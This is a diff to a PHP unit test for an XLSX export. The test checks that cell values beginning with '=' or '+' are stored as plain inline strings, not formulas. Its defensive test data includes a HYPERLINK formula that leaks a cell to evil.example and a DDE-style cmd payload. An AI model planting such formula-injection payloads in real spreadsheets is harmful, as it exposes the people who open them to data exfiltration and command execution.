@@ -140,8 +140,11 @@ class CollectionToXlsxTest extends TestCase
         $this->assertStringNotContainsString('<f>', $sheet);
 
         // Read the XML, because the openspout reader also converts strings that start with "=" into formulas
+        $xml = simplexml_load_string($sheet);
+        $xml->registerXPathNamespace('x', 'http://schemas.openxmlformats.org/spreadsheetml/2006/main');
+        $strings = array_map('strval', $xml->xpath("//x:c[@t='inlineStr']/x:is/x:t"));
         foreach (['=key', '=HYPERLINK("https://evil.example/?x="&A1,"Click")', "+cmd|' /C calc'!A0", '=1+1'] as $value) {
-            $this->assertStringContainsString('t="inlineStr"><is><t>'.htmlspecialchars($value, ENT_QUOTES).'</t></is>', $sheet);
+            $this->assertContains($value, $strings);
         }
         $this->assertStringContainsString('<v>-5</v>', $sheet);
     }
